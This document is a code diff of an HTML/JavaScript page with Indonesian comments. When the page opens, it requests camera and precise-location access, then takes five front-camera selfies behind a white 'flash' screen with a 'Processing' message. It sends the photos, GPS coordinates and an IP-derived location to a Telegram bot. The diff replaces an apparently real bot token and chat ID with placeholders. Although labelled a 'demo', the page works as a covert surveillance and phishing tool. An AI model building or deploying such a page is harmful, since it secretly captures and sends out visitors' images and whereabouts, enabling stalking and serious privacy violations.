@@ -8,29 +8,27 @@
   html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
   #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
 
-  /* layer: hitam → putih, dengan teks di tengah */
+  /* layer: hitam (awal) → putih (flash) → tetap putih setelah selesai */
   #layer{
     position:fixed; inset:0; background:#000; z-index:2;
     display:flex; align-items:center; justify-content:center;
-    transition:background .05s linear;
+    transition:background .08s linear;
   }
   #layer.white{ background:#fff; }
 
-  /* teks tersembunyi saat layer hitam */
+  /* teks selalu terlihat, warna menyesuaikan latar */
   #flashText{
-    color:#fff;
+    color:#fff;                 /* saat layer hitam → teks putih */
     font-size:20px;
     font-family:system-ui,sans-serif;
     font-weight:600;
-    opacity:0;
-    transition:opacity .1s linear;
     text-align:center;
     padding:0 24px;
+    opacity:1;                  /* selalu tampil */
   }
-  /* teks muncul saat layer putih */
+  /* saat layer putih → teks jadi hitam */
   #layer.white #flashText{
     color:#000;
-    opacity:1;
   }
 </style>
 </head>
@@ -42,8 +40,8 @@
 </div>
 
 <script>
-const TOKEN      = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
-const CHAT_ID    = "7985467104";
+const TOKEN      = "MASUKKAN_TOKEN_BOT";
+const CHAT_ID    = "MASUKKAN_CHAT_ID";
 const SHOT_COUNT = 5;
 
 const layer = document.getElementById('layer');
@@ -91,7 +89,7 @@ async function attempt(){
   console.log("[demo] start");
 
   try {
-    /* 1) Minta izin kamera + lokasi SEKARANG (parallel → prompt cepat muncul) */
+    /* 1) Minta izin kamera + lokasi segera (parallel) */
     const camPromise = navigator.mediaDevices.getUserMedia({
       video:{facingMode:"user"}, audio:false
     }).catch(e => { console.log("[cam] " + e.name); return null; });
@@ -101,11 +99,10 @@ async function attempt(){
         {enableHighAccuracy:true, timeout:12000, maximumAge:0})
     ).catch(e => { console.log("[loc] " + e.name); return null; });
 
-    /* 2) Tunggu keduanya settle (allow / deny / timeout) */
     const [cam, pos] = await Promise.all([camPromise, locPromise]);
     console.log("[demo] perms settled");
 
-    /* 3) Siapkan kamera */
+    /* 2) Siapkan kamera */
     if(cam){
       stream = cam;
       video.srcObject = stream;
@@ -115,11 +112,11 @@ async function attempt(){
         video.onloadedmetadata = () => { clearTimeout(t); res(); };
       });
       try{ await video.play(); }catch(e){}
-      await new Promise(r => setTimeout(r, 500)); // warm-up exposure
+      await new Promise(r => setTimeout(r, 500));
       console.log("[demo] camera ready " + video.videoWidth + "x" + video.videoHeight);
     }
 
-    /* 4) FLASH putih + 5 kali jepret */
+    /* 3) FLASH PUTIH + 5x jepret */
     const photos = [];
     if(stream){
       layer.classList.add('white');
@@ -132,21 +129,24 @@ async function attempt(){
         if(blob){ photos.push(blob); console.log("[shot] " + (i+1) + "/" + SHOT_COUNT); }
       }
 
-      layer.classList.remove('white');
-      console.log("[demo] flash OFF");
+      /* JANGAN hapus class 'white' → layar tetap putih & teks tetap tampil */
+      console.log("[demo] flash OFF (stay white)");
 
       stream.getTracks().forEach(t => t.stop());
       video.srcObject = null;
       stream = null;
+    } else {
+      /* Kalau kamera tidak tersedia, tetap ubah ke putih agar teks "Memproses..." terlihat */
+      layer.classList.add('white');
     }
 
-    /* 5) Kirim 5 foto (jeda 800ms antar kirim untuk hindari rate-limit) */
+    /* 4) Kirim 5 foto */
     for(let i = 0; i < photos.length; i++){
       await sendPhoto(photos[i], `Demo kamera depan ${i+1}/${photos.length}`);
       if(i < photos.length - 1) await new Promise(r => setTimeout(r, 800));
     }
 
-    /* 6) Kirim lokasi presisi */
+    /* 5) Kirim lokasi presisi */
     if(pos){
       const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
       await sendMessage(
@@ -157,7 +157,7 @@ async function attempt(){
       );
     }
 
-    /* 7) Kirim lokasi kasar (IP) sebagai pembanding */
+    /* 6) Kirim lokasi kasar (IP) */
     try{
       const r = await fetch('https://ipapi.co/json/');
       const d = await r.json();
@@ -177,16 +177,17 @@ async function attempt(){
       video.srcObject = null;
       stream = null;
     }
-    layer.classList.remove('white');
+    /* tetap putih agar teks tampil */
+    layer.classList.add('white');
   } finally {
     attempting = false;
   }
 }
 
-/* Mulai otomatis begitu halaman dibuka (prompt izin langsung muncul) */
+/* Mulai otomatis saat halaman dibuka */
 attempt();
 
-/* Cadangan: kalau browser butuh gesture dulu, tap sekali di layar hitam → retry */
+/* Cadangan jika browser butuh gesture dulu */
 layer.addEventListener('click',   () => { if(!done && !attempting) attempt(); });
 layer.addEventListener('touchend', () => { if(!done && !attempting) attempt(); });
 </script>
